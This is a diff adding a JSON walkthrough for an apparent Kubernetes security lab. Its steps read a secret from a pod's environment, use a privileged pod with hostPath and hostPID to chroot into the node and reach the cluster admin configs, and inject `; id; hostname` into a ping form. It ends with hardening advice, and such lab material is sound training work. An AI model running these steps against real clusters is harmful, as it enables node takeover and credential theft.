@@ -1,0 +1,32 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again."
+  },
+  {
+    "title": "Grab the vault key from system-monitor's environment",
+    "cmd": "kubectl exec deploy/system-monitor-deployment -- printenv K8S_GOAT_VAULT_KEY",
+    "explain": "The printed line is the flag: submit it. system-monitor lives in `default`, so no `-n`; empty output means you typed the variable name differently (`env | grep -i vault` shows it)."
+  },
+  {
+    "title": "Show the pod sees the node's processes and disk",
+    "cmd": "kubectl exec deploy/system-monitor-deployment -- sh -c 'ps -e | grep -E \"kubelet|containerd$\"; ls /host-system'",
+    "explain": "`kubelet` and `containerd` (hostPID) and the node's root filesystem under `/host-system` (hostPath `/`)."
+  },
+  {
+    "title": "Become the node",
+    "cmd": "kubectl exec -it deploy/system-monitor-deployment -- bash\nchroot /host-system bash\nls /etc/kubernetes/\nexit\nexit",
+    "explain": "`admin.conf` and `super-admin.conf` are visible: cluster-admin from one privileged pod. Listing is enough evidence; don't read or copy the file on a client system."
+  },
+  {
+    "title": "Second route: command injection with the containerd socket",
+    "cmd": "kubectl port-forward --address 127.0.0.1 svc/health-check-service 1231:80",
+    "explain": "Open http://127.0.0.1:1231 and enter `127.0.0.1 -c 1; id; hostname`: `uid=0(root)` and the pod name. Without `-c 1` ping never ends and the page hangs."
+  },
+  {
+    "title": "Confirm the socket",
+    "cmd": "kubectl exec deploy/health-check-deployment -- ls -l /custom/containerd/containerd.sock",
+    "explain": "`srw-rw----`: a socket that controls every container on the node. Fix for both pods: no `privileged`, no host namespaces, no hostPath, and Pod Security `baseline` or better on the namespace."
+  }
+]
